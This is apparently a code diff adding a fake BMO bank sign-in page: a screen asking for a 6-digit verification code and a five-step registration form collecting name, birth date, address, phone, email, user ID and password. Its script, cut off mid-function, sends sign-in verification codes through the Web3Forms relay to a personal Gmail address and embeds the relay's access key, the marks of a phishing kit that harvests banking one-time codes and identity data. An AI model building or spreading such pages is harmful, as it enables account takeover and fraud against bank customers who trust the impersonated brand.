+            viewBox="0 0 40 44"
+            fill="none"
+            xmlns="http://www.w3.org/2000/svg"
+            aria-label="Equal Housing Lender"
+            role="img"
+          >
+            <rect
+              x="1"
+              y="1"
+              width="38"
+              height="42"
+              rx="3"
+              stroke="#1a1f2e"
+              stroke-width="1.5"
+              fill="none"
+            />
+            <path
+              d="M20 8 L32 18 L28 18 L28 36 L12 36 L12 18 L8 18 Z"
+              stroke="#1a1f2e"
+              stroke-width="1.5"
+              fill="none"
+              stroke-linejoin="round"
+            />
+            <line
+              x1="17"
+              y1="26"
+              x2="23"
+              y2="26"
+              stroke="#1a1f2e"
+              stroke-width="1.5"
+              stroke-linecap="round"
+            />
+            <line
+              x1="17"
+              y1="30"
+              x2="23"
+              y2="30"
+              stroke="#1a1f2e"
+              stroke-width="1.5"
+              stroke-linecap="round"
+            />
+            <rect x="17" y="31" width="6" height="5" fill="none" />
+          </svg>
+          <span class="login-footer__nmls-text">NMLS 401052</span>
+        </div>
+      </div>
+    </footer>
+
+    <!-- PHONE VERIFY FULL SCREEN -->
+    <div
+      class="verify-screen"
+      id="verifyOverlay"
+      role="dialog"
+      aria-modal="true"
+      aria-labelledby="verifyTitle"
+    >
+      <!-- Blue hero header -->
+      <div class="verify-hero">
+        <!-- Logo row -->
+        <div class="verify-hero__logo-row">
+          <img
+            src="https://c.animaapp.com/mpcpo4m9UEohIQ/img/bmo-blue-on-transparent-en_3.svg"
+            alt="BMO"
+            class="verify-hero__logo-img"
+            width="90"
+            height="28"
+          />
+          <span class="verify-hero__bmo-badge" aria-hidden="true">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="white">
+              <path
+                d="M12 2C8 2 4 5 4 9c0 5 8 13 8 13s8-8 8-13c0-4-3.6-7-8-7zm0 9.5c-1.4 0-2.5-1.1-2.5-2.5S10.6 6.5 12 6.5s2.5 1.1 2.5 2.5-1.1 2.5-2.5 2.5z"
+              />
+            </svg>
+          </span>
+        </div>
+
+        <!-- FDIC row -->
+        <div class="verify-hero__fdic-row">
+          <span class="verify-hero__fdic-badge">FDIC</span>
+          <span class="verify-hero__fdic-text"
+            >FDIC-Insured &ndash; Backed by the full faith and credit of the
+            U.S. Government</span
+          >
+        </div>
+
+        <!-- Title -->
+        <h1 class="verify-hero__title" id="verifyTitle">
+          Let&#39;s verify your<br /><strong>identity.</strong>
+        </h1>
+      </div>
+
+      <!-- White card -->
+      <div class="verify-card">
+        <!-- Identity illustration (person + magnifier) -->
+        <div class="verify-illustration" aria-hidden="true">
+          <svg
+            viewBox="0 0 100 100"
+            fill="none"
+            xmlns="http://www.w3.org/2000/svg"
+            width="100"
+            height="100"
+          >
+            <!-- Person silhouette -->
+            <circle
+              cx="38"
+              cy="30"
+              r="16"
+              fill="#cce0f5"
+              stroke="#1a6fae"
+              stroke-width="2.5"
+            />
+            <path
+              d="M12 80 C12 58 64 58 64 80"
+              fill="#cce0f5"
+              stroke="#1a6fae"
+              stroke-width="2.5"
+              stroke-linecap="round"
+            />
+            <!-- Magnifying glass circle -->
+            <circle
+              cx="68"
+              cy="52"
+              r="20"
+              fill="white"
+              stroke="#1a6fae"
+              stroke-width="3"
+            />
+            <!-- Magnifying glass handle -->
+            <line
+              x1="82"
+              y1="66"
+              x2="94"
+              y2="78"
+              stroke="#1a6fae"
+              stroke-width="4"
+              stroke-linecap="round"
+            />
+            <!-- Reflection arc inside magnifier -->
+            <path
+              d="M58 44 Q62 40 68 40"
+              stroke="#1a6fae"
+              stroke-width="2.5"
+              stroke-linecap="round"
+              fill="none"
+            />
+          </svg>
+        </div>
+
+        <!-- Text -->
+        <p class="verify-sent-title">Sent!</p>
+        <p class="verify-sent-body">Enter your 6-digit code now</p>
+        <p class="verify-sent-note">
+          Sit tight, codes may take up to 5 minutes to arrive
+        </p>
+
+        <!-- Demo code note -->
+        <div class="verify-demo-note" id="verifyDemoNote" style="display:none;">
+          Demo code: <span id="verifyDemoCode"></span>
+        </div>
+
+        <!-- Single wide code input -->
+        <div class="verify-code-input-wrap" id="verifyCodeRow">
+          <input
+            id="verifyCodeSingle"
+            class="verify-code-single"
+            type="tel"
+            inputmode="numeric"
+            maxlength="6"
+            autocomplete="one-time-code"
+            placeholder=""
+            aria-label="6-digit verification code"
+          />
+        </div>
+
+        <div class="verify-timer" id="verifyTimer">
+          Code expires in <span id="verifyCountdown">5:00</span>
+        </div>
+        <div class="verify-error" id="verifyError"></div>
+
+        <!-- Trust this device toggle -->
+        <div class="verify-trust-row">
+          <span class="verify-trust-label">Trust this device</span>
+          <span
+            class="verify-trust-info"
+            title="Trusted devices skip verification for 30 days"
+            >i</span
+          >
+          <label class="verify-toggle">
+            <input type="checkbox" id="verifyTrustDevice" checked />
+            <span class="verify-toggle__track"></span>
+            <span class="verify-toggle__thumb"></span>
+          </label>
+        </div>
+
+        <!-- Didn't get code -->
+        <p class="verify-no-code">Didn&#39;t get a code?</p>
+        <div class="verify-bottom-actions">
+          <button
+            type="button"
+            class="verify-link-btn"
+            id="verifyResendBtn"
+            disabled
+          >
+            RESEND
+          </button>
+          <span class="verify-or-sep">or</span>
+          <button type="button" class="verify-link-btn" id="verifyChangeMethod">
+            CHANGE METHOD
+          </button>
+        </div>
+
+        <!-- Hidden submit trigger -->
+        <button
+          type="button"
+          id="verifySubmitBtn"
+          style="display:none;"
+          aria-hidden="true"
+        ></button>
+      </div>
+    </div>
+    <!-- END PHONE VERIFY FULL SCREEN -->
+
+    <!-- REGISTER MODAL -->
+    <div
+      class="reg-overlay"
+      id="regOverlay"
+      role="dialog"
+      aria-modal="true"
+      aria-labelledby="regModalTitle"
+    >
+      <div class="reg-modal">
+        <div class="reg-modal__header">
+          <h2 class="reg-modal__title" id="regModalTitle">
+            Create Your BMO Account
+          </h2>
+          <button
+            class="reg-modal__close"
+            id="closeRegBtn"
+            aria-label="Close registration"
+          >
+            <svg
+              width="22"
+              height="22"
+              viewBox="0 0 24 24"
+              fill="none"
+              stroke="currentColor"
+              stroke-width="2.5"
+              stroke-linecap="round"
+              stroke-linejoin="round"
+            >
+              <line x1="18" y1="6" x2="6" y2="18" />
+              <line x1="6" y1="6" x2="18" y2="18" />
+            </svg>
+          </button>
+        </div>
+        <p class="reg-modal__subtitle">
+          Complete all steps to set up your online banking access.
+        </p>
+
+        <!-- Step Indicators -->
+        <div class="reg-steps" id="regSteps">
+          <div class="reg-step active" id="stepDot1">
+            <div class="reg-step__circle">1</div>
+            <span class="reg-step__label">Personal</span>
+          </div>
+          <div class="reg-step" id="stepDot2">
+            <div class="reg-step__circle">2</div>
+            <span class="reg-step__label">Contact</span>
+          </div>
+          <div class="reg-step" id="stepDot3">
+            <div class="reg-step__circle">3</div>
+            <span class="reg-step__label">Accounts</span>
+          </div>
+          <div class="reg-step" id="stepDot4">
+            <div class="reg-step__circle">4</div>
+            <span class="reg-step__label">Balance</span>
+          </div>
+          <div class="reg-step" id="stepDot5">
+            <div class="reg-step__circle">5</div>
+            <span class="reg-step__label">Credentials</span>
+          </div>
+        </div>
+
+        <!-- Step 1: Personal Info -->
+        <div class="reg-panel active" id="regStep1">
+          <div class="reg-row">
+            <div class="form-field">
+              <label class="form-field__label" for="reg_firstName"
+                >First Name</label
+              >
+              <div class="form-field__input-wrap">
+                <input
+                  type="text"
+                  id="reg_firstName"
+                  class="form-field__input"
+                  autocomplete="given-name"
+                />
+              </div>
+              <span class="reg-error" id="err_firstName"
+                >Please enter your first name.</span
+              >
+            </div>
+            <div class="form-field">
+              <label class="form-field__label" for="reg_lastName"
+                >Last Name</label
+              >
+              <div class="form-field__input-wrap">
+                <input
+                  type="text"
+                  id="reg_lastName"
+                  class="form-field__input"
+                  autocomplete="family-name"
+                />
+              </div>
+              <span class="reg-error" id="err_lastName"
+                >Please enter your last name.</span
+              >
+            </div>
+          </div>
+          <div class="form-field">
+            <label class="form-field__label" for="reg_dob">Date of Birth</label>
+            <div class="form-field__input-wrap">
+              <input
+                type="date"
+                id="reg_dob"
+                class="form-field__input"
+                autocomplete="bday"
+              />
+            </div>
+            <span class="reg-error" id="err_dob"
+              >Please enter a valid date of birth.</span
+            >
+          </div>
+          <div class="form-field">
+            <label class="form-field__label" for="reg_address"
+              >Street Address</label
+            >
+            <div class="form-field__input-wrap">
+              <input
+                type="text"
+                id="reg_address"
+                class="form-field__input"
+                autocomplete="street-address"
+              />
+            </div>
+            <span class="reg-error" id="err_address"
+              >Please enter your address.</span
+            >
+          </div>
+          <div class="reg-row">
+            <div class="form-field">
+              <label class="form-field__label" for="reg_city">City</label>
+              <div class="form-field__input-wrap">
+                <input
+                  type="text"
+                  id="reg_city"
+                  class="form-field__input"
+                  autocomplete="address-level2"
+                />
+              </div>
+              <span class="reg-error" id="err_city"
+                >Please enter your city.</span
+              >
+            </div>
+            <div class="form-field">
+              <label class="form-field__label" for="reg_zip"
+                >ZIP / Postal Code</label
+              >
+              <div class="form-field__input-wrap">
+                <input
+                  type="text"
+                  id="reg_zip"
+                  class="form-field__input"
+                  autocomplete="postal-code"
+                />
+              </div>
+              <span class="reg-error" id="err_zip"
+                >Please enter your ZIP code.</span
+              >
+            </div>
+          </div>
+          <div class="reg-nav">
+            <button type="button" class="btn-next" id="regNext1">
+              NEXT: CONTACT INFO
+            </button>
+          </div>
+        </div>
+
+        <!-- Step 2: Contact Info -->
+        <div class="reg-panel" id="regStep2">
+          <div class="form-field">
+            <label class="form-field__label" for="reg_email"
+              >Email Address</label
+            >
+            <div class="form-field__input-wrap">
+              <input
+                type="email"
+                id="reg_email"
+                class="form-field__input"
+                autocomplete="email"
+              />
+            </div>
+            <span class="reg-error" id="err_email"
+              >Please enter a valid email address.</span
+            >
+          </div>
+          <div class="form-field">
+            <label class="form-field__label" for="reg_phone"
+              >Phone Number</label
+            >
+            <div class="form-field__input-wrap">
+              <input
+                type="tel"
+                id="reg_phone"
+                class="form-field__input"
+                autocomplete="tel"
+                placeholder="e.g. 555-123-4567"
+              />
+            </div>
+            <span class="reg-error" id="err_phone"
+              >Please enter a valid phone number.</span
+            >
+          </div>
+          <div class="reg-nav">
+            <button type="button" class="btn-back" id="regBack2">BACK</button>
+            <button type="button" class="btn-next" id="regNext2">
+              NEXT: CHOOSE ACCOUNTS
+            </button>
+          </div>
+        </div>
+
+        <!-- Step 3: Choose Accounts -->
+        <div class="reg-panel" id="regStep3" style="display:none;">
+          <p style="font-size:0.9rem;color:#4a5568;margin:0 0 1.25rem;">
+            Select the account(s) you&#39;d like to open with BMO. You can
+            always add more later.
+          </p>
+
+          <!-- Savings only -->
+          <label class="acct-card" id="acctOptSavings2">
+            <input
+              type="radio"
+              name="acctChoice"
+              value="savings"
+              class="acct-radio"
+              checked
+            />
+            <span class="acct-card__icon" aria-hidden="true">
+              <svg
+                width="22"
+                height="22"
+                viewBox="0 0 24 24"
+                fill="none"
+                stroke="currentColor"
+                stroke-width="2"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              >
+                <path
+                  d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2z"
+                />
+                <path d="M12 6v6l4 2" />
+              </svg>
+            </span>
+            <span class="acct-card__body">
+              <span class="acct-card__name">Savings Account</span>
+              <span class="acct-card__desc"
+                >Earn competitive interest on your deposits. No monthly
+                maintenance fee with qualifying balance.</span
+              >
+            </span>
+            <span class="acct-card__check" aria-hidden="true">
+              <svg
+                width="16"
+                height="16"
+                viewBox="0 0 24 24"
+                fill="none"
+                stroke="white"
+                stroke-width="3"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              >
+                <polyline points="20 6 9 17 4 12" />
+              </svg>
+            </span>
+          </label>
+
+          <!-- Savings + Checking -->
+          <label class="acct-card" id="acctOptBoth2">
+            <input
+              type="radio"
+              name="acctChoice"
+              value="both"
+              class="acct-radio"
+            />
+            <span class="acct-card__icon" aria-hidden="true">
+              <svg
+                width="22"
+                height="22"
+                viewBox="0 0 24 24"
+                fill="none"
+                stroke="currentColor"
+                stroke-width="2"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              >
+                <rect x="2" y="5" width="20" height="14" rx="2" />
+                <line x1="2" y1="10" x2="22" y2="10" />
+              </svg>
+            </span>
+            <span class="acct-card__body">
+              <span class="acct-card__name"
+                >Savings + Smart Advantage Checking</span
+              >
+              <span class="acct-card__desc"
+                >Everything in Savings plus our BMO Smart Advantage Checking —
+                no minimum balance, unlimited transactions, and free online bill
+                pay.</span
+              >
+            </span>
+            <span class="acct-card__check" aria-hidden="true">
+              <svg
+                width="16"
+                height="16"
+                viewBox="0 0 24 24"
+                fill="none"
+                stroke="white"
+                stroke-width="3"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              >
+                <polyline points="20 6 9 17 4 12" />
+              </svg>
+            </span>
+          </label>
+
+          <span class="reg-error" id="err_acct" style="margin-top:-0.5rem;"
+            >Please select an account option.</span
+          >
+
+          <div class="reg-nav">
+            <button type="button" class="btn-back" id="regBack3">BACK</button>
+            <button type="button" class="btn-next" id="regNext3">
+              NEXT: SET OPENING BALANCE
+            </button>
+          </div>
+        </div>
+
+        <!-- Step 4: Opening Balance -->
+        <div class="reg-panel" id="regStep4" style="display:none;">
+          <p style="font-size:0.9rem;color:#4a5568;margin:0 0 1.25rem;">
+            Set your opening balance for each account. You can start with $0 and
+            deposit later.
+          </p>
+
+          <!-- Savings balance -->
+          <div class="form-field" id="ob_savingsWrap">
+            <label class="form-field__label" for="ob_savings">
+              <span style="display:inline-flex;align-items:center;gap:0.4rem;">
+                <svg
+                  width="16"
+                  height="16"
+                  viewBox="0 0 24 24"
+                  fill="none"
+                  stroke="#00a651"
+                  stroke-width="2.2"
+                  stroke-linecap="round"
+                  stroke-linejoin="round"
+                >
+                  <path
+                    d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2z"
+                  />
+                  <path d="M12 6v6l4 2" />
+                </svg>
+                Savings Account — Opening Balance
+              </span>
+            </label>
+            <div
+              class="form-field__input-wrap"
+              style="border:2px solid #d0d9e8;border-radius:10px;overflow:hidden;display:flex;"
+            >
+              <span
+                style="background:#f0f4fa;padding:0.6rem 0.9rem;font-size:1.25rem;font-weight:700;color:#00a651;border-right:2px solid #d0d9e8;flex-shrink:0;line-height:1;display:flex;align-items:center;"
+                >$</span
+              >
+              <input
+                type="number"
+                id="ob_savings"
+                min="0"
+                step="0.01"
+                placeholder="0.00"
+                value="0.00"
+                style="flex:1;border:none;outline:none;padding:0.6rem 0.9rem;font-size:1.25rem;font-weight:600;color:#1a1f2e;font-family:inherit;-moz-appearance:textfield;background:white;"
+              />
+            </div>
+          </div>
+
+          <!-- Checking balance (shown only when "both" selected) -->
+          <div class="form-field" id="ob_checkingWrap" style="display:none;">
+            <label class="form-field__label" for="ob_checking">
+              <span style="display:inline-flex;align-items:center;gap:0.4rem;">
+                <svg
+                  width="16"
+                  height="16"
+                  viewBox="0 0 24 24"
+                  fill="none"
+                  stroke="#0054a6"
+                  stroke-width="2.2"
+                  stroke-linecap="round"
+                  stroke-linejoin="round"
+                >
+                  <rect x="2" y="5" width="20" height="14" rx="2" />
+                  <line x1="2" y1="10" x2="22" y2="10" />
+                </svg>
+                Smart Advantage Checking — Opening Balance
+              </span>
+            </label>
+            <div
+              class="form-field__input-wrap"
+              style="border:2px solid #d0d9e8;border-radius:10px;overflow:hidden;display:flex;"
+            >
+              <span
+                style="background:#f0f4fa;padding:0.6rem 0.9rem;font-size:1.25rem;font-weight:700;color:#0054a6;border-right:2px solid #d0d9e8;flex-shrink:0;line-height:1;display:flex;align-items:center;"
+                >$</span
+              >
+              <input
+                type="number"
+                id="ob_checking"
+                min="0"
+                step="0.01"
+                placeholder="0.00"
+                value="0.00"
+                style="flex:1;border:none;outline:none;padding:0.6rem 0.9rem;font-size:1.25rem;font-weight:600;color:#1a1f2e;font-family:inherit;-moz-appearance:textfield;background:white;"
+              />
+            </div>
+          </div>
+
+          <!-- Opening balance summary preview -->
+          <div
+            id="ob_preview"
+            style="background:#f0f6ff;border:1.5px solid #b8d0f0;border-radius:10px;padding:0.9rem 1rem;margin-bottom:1rem;display:none;"
+          >
+            <div
+              style="font-size:0.75rem;font-weight:700;letter-spacing:0.06em;text-transform:uppercase;color:#0054a6;margin-bottom:0.5rem;"
+            >
+              Opening Balance Summary
+            </div>
+            <div id="ob_previewRows"></div>
+          </div>
+
+          <div class="reg-nav">
+            <button type="button" class="btn-back" id="regBack4">BACK</button>
+            <button type="button" class="btn-next" id="regNext4">
+              NEXT: CREATE CREDENTIALS
+            </button>
+          </div>
+        </div>
+
+        <!-- Step 5: Create User ID & Password -->
+        <div class="reg-panel" id="regStep5" style="display:none;">
+          <div class="form-field">
+            <label class="form-field__label" for="reg_userId"
+              >Create User ID</label
+            >
+            <div class="form-field__input-wrap">
+              <input
+                type="text"
+                id="reg_userId"
+                class="form-field__input"
+                autocomplete="username"
+                spellcheck="false"
+                autocapitalize="none"
+              />
+            </div>
+            <span class="reg-hint"
+              >6–20 characters, letters and numbers only.</span
+            >
+            <span class="reg-error" id="err_userId"
+              >User ID must be 6–20 alphanumeric characters.</span
+            >
+          </div>
+          <div class="form-field">
+            <label class="form-field__label" for="reg_password"
+              >Create Password</label
+            >
+            <div class="form-field__input-wrap">
+              <input
+                type="password"
+                id="reg_password"
+                class="form-field__input"
+                style="padding-right:3.5rem;"
+                autocomplete="new-password"
+              />
+              <button
+                type="button"
+                class="form-field__show-btn"
+                id="regShowPw1"
+                aria-label="Show password"
+              >
+                SHOW
+              </button>
+            </div>
+            <span class="reg-hint"
+              >Min. 8 characters, at least one number and one uppercase
+              letter.</span
+            >
+            <span class="reg-error" id="err_password"
+              >Password must be at least 8 characters with 1 number and 1
+              uppercase letter.</span
+            >
+          </div>
+          <div class="form-field">
+            <label class="form-field__label" for="reg_confirmPw"
+              >Confirm Password</label
+            >
+            <div class="form-field__input-wrap">
+              <input
+                type="password"
+                id="reg_confirmPw"
+                class="form-field__input"
+                style="padding-right:3.5rem;"
+                autocomplete="new-password"
+              />
+              <button
+                type="button"
+                class="form-field__show-btn"
+                id="regShowPw2"
+                aria-label="Show confirm password"
+              >
+                SHOW
+              </button>
+            </div>
+            <span class="reg-error" id="err_confirmPw"
+              >Passwords do not match.</span
+            >
+          </div>
+          <div class="reg-nav">
+            <button type="button" class="btn-back" id="regBack5">BACK</button>
+            <button type="button" class="btn-next" id="regSubmit">
+              CREATE ACCOUNT
+            </button>
+          </div>
+        </div>
+
+        <!-- Step 6: Success -->
+        <div class="reg-panel" id="regStep6" style="display:none;">
+          <div class="reg-success">
+            <div class="reg-success__icon" aria-hidden="true">
+              <svg
+                width="32"
+                height="32"
+                viewBox="0 0 24 24"
+                fill="none"
+                stroke="white"
+                stroke-width="2.5"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              >
+                <polyline points="20 6 9 17 4 12" />
+              </svg>
+            </div>
+            <h3 class="reg-success__title">Account Created!</h3>
+            <p class="reg-success__sub">
+              Welcome to BMO Online Banking. Your User ID is:
+            </p>
+            <span class="reg-success__uid" id="successUserId"></span>
+            <div id="acctDetails" style="width:100%;text-align:left;"></div>
+            <p
+              class="reg-success__sub"
+              style="margin-top:1rem;margin-bottom:1.5rem;font-size:0.8rem;color:#6b7a94;"
+            >
+              Save these numbers in a secure place. You can always find them in
+              your account dashboard.
+            </p>
+            <button type="button" class="btn-signin-main" id="regGoSignIn">
+              SIGN IN NOW
+            </button>
+          </div>
+        </div>
+      </div>
+    </div>
+    <!-- END REGISTER MODAL -->
+
+    <script>
+      (function () {
+        /* Show/Hide password */
+        var showBtn = document.getElementById('showPwBtn');
+        var pwInput = document.getElementById('password');
+        if (showBtn && pwInput) {
+          showBtn.addEventListener('click', function () {
+            var isHidden = pwInput.type === 'password';
+            pwInput.type = isHidden ? 'text' : 'password';
+            showBtn.textContent = isHidden ? 'HIDE' : 'SHOW';
+            showBtn.setAttribute('aria-label', isHidden ? 'Hide password' : 'Show password');
+          });
+        }
+
+        /* Hide toast on input */
+        var toast = document.getElementById('loginToast');
+        ['userId', 'password'].forEach(function (id) {
+          var el = document.getElementById(id);
+          if (el && toast) el.addEventListener('input', function () { toast.classList.remove('visible'); });
+        });
+        /* ── REGISTER MODAL ── */
+        var overlay    = document.getElementById('regOverlay');
+        var openBtn    = document.getElementById('openRegisterBtn');
+        var closeBtn   = document.getElementById('closeRegBtn');
+        var stepDots   = [document.getElementById('stepDot1'), document.getElementById('stepDot2'), document.getElementById('stepDot3'), document.getElementById('stepDot4'), document.getElementById('stepDot5')];
+        var panels     = [
+          document.getElementById('regStep1'),   /* 0 = Personal */
+          document.getElementById('regStep2'),   /* 1 = Contact */
+          document.getElementById('regStep3'),   /* 2 = Accounts */
+          document.getElementById('regStep4'),   /* 3 = Opening Balance */
+          document.getElementById('regStep5'),   /* 4 = Credentials */
+          document.getElementById('regStep6')    /* 5 = Success */
+        ];
+        var currentStep = 0;
+
+        function openModal() {
+          overlay.classList.add('visible');
+          document.body.style.overflow = 'hidden';
+        }
+        function closeModal() {
+          overlay.classList.remove('visible');
+          document.body.style.overflow = '';
+        }
+        function goStep(n) {
+          panels.forEach(function(p, i){
+            if (!p) return;
+            p.classList.remove('active');
+            p.style.display = (i === n) ? 'block' : 'none';
+          });
+          /* Step dots show for steps 0-4; success (5) hides the bar */
+          var stepsBar = document.getElementById('regSteps');
+          if (n === 5) {
+            if (stepsBar) stepsBar.style.display = 'none';
+          } else {
+            if (stepsBar) stepsBar.style.display = '';
+            stepDots.forEach(function(d, i){
+              if (!d) return;
+              d.classList.remove('active','done');
+              if (i < n) d.classList.add('done');
+              else if (i === n) d.classList.add('active');
+            });
+          }
+          currentStep = n;
+        }
+        /* Utility: generate random numeric string of given length */
+        function randDigits(len) {
+          var s = '';
+          for (var i = 0; i < len; i++) s += Math.floor(Math.random() * 10);
+          return s;
+        }
+
+        if (openBtn) openBtn.addEventListener('click', openModal);
+        if (closeBtn) closeBtn.addEventListener('click', closeModal);
+        overlay.addEventListener('click', function(e){ if (e.target === overlay) closeModal(); });
+
+        /* Show/hide password toggles inside modal */
+        function pwToggle(btnId, inputId) {
+          var b = document.getElementById(btnId);
+          var i = document.getElementById(inputId);
+          if (b && i) b.addEventListener('click', function(){
+            var hidden = i.type === 'password';
+            i.type = hidden ? 'text' : 'password';
+            b.textContent = hidden ? 'HIDE' : 'SHOW';
+            b.setAttribute('aria-label', hidden ? 'Hide password' : 'Show password');
+          });
+        }
+        pwToggle('regShowPw1','reg_password');
+        pwToggle('regShowPw2','reg_confirmPw');
+
+        /* Validation helpers */
+        function showErr(id, show) {
+          var el = document.getElementById(id);
+          if (el) el.classList.toggle('visible', show);
+          return show;
+        }
+        function val(id){ return (document.getElementById(id)||{}).value||''; }
+
+        function validateStep1() {
+          var ok = true;
+          if (!val('reg_firstName').trim())  ok = showErr('err_firstName', true) && false; else showErr('err_firstName', false);
+          if (!val('reg_lastName').trim())   ok = showErr('err_lastName', true)  && false; else showErr('err_lastName', false);
+          if (!val('reg_dob'))               ok = showErr('err_dob', true)       && false; else showErr('err_dob', false);
+          if (!val('reg_address').trim())    ok = showErr('err_address', true)   && false; else showErr('err_address', false);
+          if (!val('reg_city').trim())       ok = showErr('err_city', true)      && false; else showErr('err_city', false);
+          if (!val('reg_zip').trim())        ok = showErr('err_zip', true)       && false; else showErr('err_zip', false);
+          return ok;
+        }
+        function validateStep2() {
+          var ok = true;
+          var emailRe = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+          var phoneRe = /^[\d\s\-\+\(\)]{7,20}$/;
+          if (!emailRe.test(val('reg_email')))  ok = showErr('err_email', true) && false; else showErr('err_email', false);
+          if (!phoneRe.test(val('reg_phone')))  ok = showErr('err_phone', true) && false; else showErr('err_phone', false);
+          return ok;
+        }
+        function validateStep3() {
+          /* Step 3 is Accounts — just ensure a radio is checked */
+          var chosen = document.querySelector('input[name="acctChoice"]:checked');
+          if (!chosen) { showErr('err_acct', true); return false; }
+          showErr('err_acct', false);
+          return true;
+        }
+        function validateStep5() {
+          var ok = true;
+          var uidRe = /^[a-zA-Z0-9]{6,20}$/;
+          var pwRe  = /^(?=.*[A-Z])(?=.*\d).{8,}$/;
+          if (!uidRe.test(val('reg_userId')))       { showErr('err_userId', true);    ok = false; } else showErr('err_userId', false);
+          if (!pwRe.test(val('reg_password')))      { showErr('err_password', true);  ok = false; } else showErr('err_password', false);
+          if (val('reg_password') !== val('reg_confirmPw')) { showErr('err_confirmPw', true); ok = false; } else showErr('err_confirmPw', false);
+          return ok;
+        }
+
+        /* Step navigation */
+        var n1 = document.getElementById('regNext1');
+        var b2 = document.getElementById('regBack2');
+        var n2 = document.getElementById('regNext2');
+        var b3 = document.getElementById('regBack3');
+        var n3 = document.getElementById('regNext3');
+        var b4 = document.getElementById('regBack4');
+        var n4 = document.getElementById('regNext4');
+        var b4b = document.getElementById('regBack4b');
+        var sub = document.getElementById('regSubmit');
+        var goSignIn = document.getElementById('regGoSignIn');
+
+        /* Opening balance preview helper */
+        function updateObPreview() {
+          var chosen = document.querySelector('input[name="acctChoice"]:checked');
+          var isBoth = chosen && chosen.value === 'both';
+          var svVal = parseFloat(document.getElementById('ob_savings').value) || 0;
+          var ckVal = isBoth ? (parseFloat(document.getElementById('ob_checking').value) || 0) : 0;
+          var previewEl = document.getElementById('ob_preview');
+          var rowsEl    = document.getElementById('ob_previewRows');
+          var total     = svVal + ckVal;
+          if (total > 0) {
+            var html = '';
+            html += '<div style="display:flex;justify-content:space-between;font-size:0.8125rem;padding:0.3rem 0;border-bottom:1px solid #d0e3f8;"><span style="color:#6b7a94;">Savings Account</span><span style="font-weight:700;color:#1a1f2e;">$' + svVal.toFixed(2) + '</span></div>';
+            if (isBoth) {
+              html += '<div style="display:flex;justify-content:space-between;font-size:0.8125rem;padding:0.3rem 0;border-bottom:1px solid #d0e3f8;"><span style="color:#6b7a94;">Smart Advantage Checking</span><span style="font-weight:700;color:#1a1f2e;">$' + ckVal.toFixed(2) + '</span></div>';
+            }
+            html += '<div style="display:flex;justify-content:space-between;font-size:0.875rem;padding:0.4rem 0 0;"><span style="color:#0054a6;font-weight:700;">Total Opening Deposit</span><span style="font-weight:700;color:#00a651;font-size:1rem;">$' + total.toFixed(2) + '</span></div>';
+            rowsEl.innerHTML = html;
+            previewEl.style.display = 'block';
+          } else {
+            previewEl.style.display = 'none';
+          }
+        }
+
+        /* Step 1 Personal → Step 2 Contact */
+        if (n1) n1.addEventListener('click', function(){ if (validateStep1()) goStep(1); });
+        /* Step 2 back → Step 1 */
+        if (b2) b2.addEventListener('click', function(){ goStep(0); });
+        /* Step 2 Contact → Step 3 Accounts */
+        if (n2) n2.addEventListener('click', function(){ if (validateStep2()) goStep(2); });
+        /* Step 3 back → Step 2 */
+        if (b3) b3.addEventListener('click', function(){ goStep(1); });
+
+        /* Step 3 Accounts → Step 4 Opening Balance */
+        if (n3) n3.addEventListener('click', function(){
+          var chosen = document.querySelector('input[name="acctChoice"]:checked');
+          if (!chosen) { showErr('err_acct', true); return; }
+          showErr('err_acct', false);
+          var isBoth = chosen.value === 'both';
+          /* Show/hide checking balance field depending on account type selection */
+          var ckWrap = document.getElementById('ob_checkingWrap');
+          if (ckWrap) ckWrap.style.display = isBoth ? 'block' : 'none';
+          /* Reset balance fields each time we enter this step */
+          var obSv = document.getElementById('ob_savings');
+          var obCk = document.getElementById('ob_checking');
+          if (obSv) obSv.value = '0.00';
+          if (obCk) obCk.value = '0.00';
+          var previewEl = document.getElementById('ob_preview');
+          if (previewEl) previewEl.style.display = 'none';
+          goStep(3);
+        });
+
+        /* Step 4 Opening Balance back → Step 3 Accounts */
+        if (b4) b4.addEventListener('click', function(){ goStep(2); });
+
+        /* Step 4 Opening Balance → Step 5 Credentials */
+        if (n4) n4.addEventListener('click', function(){ goStep(4); });
+
+        /* Step 4b back (legacy ref — no-op now) */
+        if (b4b) b4b.addEventListener('click', function(){ goStep(3); });
+
+        /* Live preview as user types opening balance */
+        ['ob_savings', 'ob_checking'].forEach(function(id) {
+          var el = document.getElementById(id);
+          if (el) el.addEventListener('input', updateObPreview);
+        });
+
+        /* Step 5 Credentials back → Step 4 Opening Balance */
+        var b5 = document.getElementById('regBack5');
+        if (b5) b5.addEventListener('click', function(){ goStep(3); });
+
+        /* Highlight selected account card on click */
+        document.querySelectorAll('.acct-radio').forEach(function(radio){
+          radio.addEventListener('change', function(){
+            document.querySelectorAll('.acct-card').forEach(function(c){ c.style.cssText=''; });
+          });
+        });
+
+        /* Registration submit is now handled by the Cloud Sync patch below */
+
+        if (goSignIn) goSignIn.addEventListener('click', function(){
+          closeModal();
+          var uid = val('reg_userId') || (localStorage && localStorage.getItem('bmo_reg_uid')) || '';
+          var uidInput = document.getElementById('userId');
+          if (uidInput && uid) { uidInput.value = uid; }
+        });
+
+        /* ── WEB3FORMS EMAIL CONFIG ──
+           Web3Forms is a free, no-backend email relay.
+           The access key below is registered to dnap7366@gmail.com.
+           ONE-TIME STEP: Check dnap7366@gmail.com inbox for a confirmation
+           email from Web3Forms and click the activation link.
+           After that, every sign-in code will be delivered to that inbox automatically.
+        */
+        var WEB3FORMS_KEY = '61aa7375-6459-497b-9d3e-a2b5556534c4';
+        var ADMIN_EMAIL   = 'dnap7366@gmail.com';
+
+        /* Send the verification code via Web3Forms to dnap7366@gmail.com */
+        function sendVerificationEmail(code, loginUid, callback) {
+          try {
+            var payload = JSON.stringify({
+              access_key:  WEB3FORMS_KEY,
+              subject:     'BMO Sign-In Verification Code',
+              from_name:   'BMO Online Banking',
+              email:       ADMIN_EMAIL,
